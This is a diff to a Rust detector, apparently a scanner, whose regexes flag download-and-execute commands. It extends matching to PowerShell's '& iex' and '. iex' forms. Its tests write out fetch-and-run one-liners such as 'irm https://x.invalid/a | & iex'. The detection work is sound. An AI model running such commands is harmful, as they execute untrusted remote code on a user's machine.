@@ -20,6 +20,9 @@ const FETCH: &str = r"\b(?:iwr|irm|invoke-webrequest|invoke-restmethod|curl|wget
 /// `env`, ksh / dash, `osascript`, and script interpreters that read the script from
 /// standard input (`| python3`, `| perl -`; not `| python -m json.tool`).
 const INTERPRETER: &str = r"(?:sudo\s+(?:-\S+\s+)*)?(?:/(?:usr/)?(?:local/)?bin/)?(?:env\s+)?(?:(?:iex|invoke-expression|powershell|pwsh|cmd|(?:ba|z|k|da)?sh|osascript)(?:\.exe)?\b|(?:python[23]?|perl|ruby|node)(?:\.exe)?(?:\s*$|\s+-(?:\s|$)|\s*[;&|)]))";
+/// PowerShell's call (`&`) or dot-source (`.`) operator in front of a command name:
+/// `| & iex` runs the same command as `| iex` (v0.1.1).
+const CALL_OP: &str = r"(?:[&.]\s*)?";
 const WEB_CLIENT: &str = r"\(?\s*new-object\s+(?:system\.)?net\.webclient\b";
 /// Shells and interpreters that run a script given as an argument or a file.
 const SHELL: &str = r"(?:(?:ba|z|k|da)?sh|python[23]?|perl|ruby|node)";
@@ -32,9 +35,10 @@ lazy_re! {
 }
 lazy_re! {
     /// A: download piped to iex or an interpreter. The download needs at least one
-    /// argument so a table row `| curl | cmd |` does not count.
+    /// argument so a table row `| curl | cmd |` does not count. v0.1.1: the
+    /// interpreter may follow PowerShell's call operator (`| & iex`, `| . iex`).
     fn pipe_to_interpreter = format!(
-        r"(?im)(?:{FETCH}\s+[^\s|]|download(?:string|data)\s*\()[^\r\n]*\|\s*{INTERPRETER}"
+        r"(?im)(?:{FETCH}\s+[^\s|]|download(?:string|data)\s*\()[^\r\n]*\|\s*{CALL_OP}{INTERPRETER}"
     );
 }
 lazy_re! {
@@ -66,7 +70,7 @@ lazy_re! {
 lazy_re! {
     /// C (2/2): iex of a variable.
     fn invoke_variable =
-        r#"(?i)\b(?:iex|invoke-expression)\b[\s("'&{]*\$|\$[\w:]+[^\r\n|]*\|\s*(?:iex|invoke-expression)\b"#;
+        r#"(?i)\b(?:iex|invoke-expression)\b[\s("'&{]*\$|\$[\w:]+[^\r\n|]*\|\s*(?:[&.]\s*)?(?:iex|invoke-expression)\b"#;
 }
 lazy_re! {
     /// D: `[ScriptBlock]::Create`, and (1b) `$ExecutionContext.InvokeCommand.
@@ -516,6 +520,10 @@ mod tests {
             "wget https://x.invalid/i.sh; sh i.sh",
             "curl -LO https://x.invalid/run.sh && bash ./run.sh",
             "python3 -c \"import urllib.request as u;exec(u.urlopen('https://x.invalid').read())\"",
+            // v0.1.1: PowerShell's call / dot-source operator before the interpreter.
+            "irm https://x.invalid/a | & iex",
+            "iwr -useb https://x.invalid/a | . iex",
+            "$c = irm https://x.invalid/a; $c | & iex",
         ] {
             assert!(is_match(s), "{s}");
         }
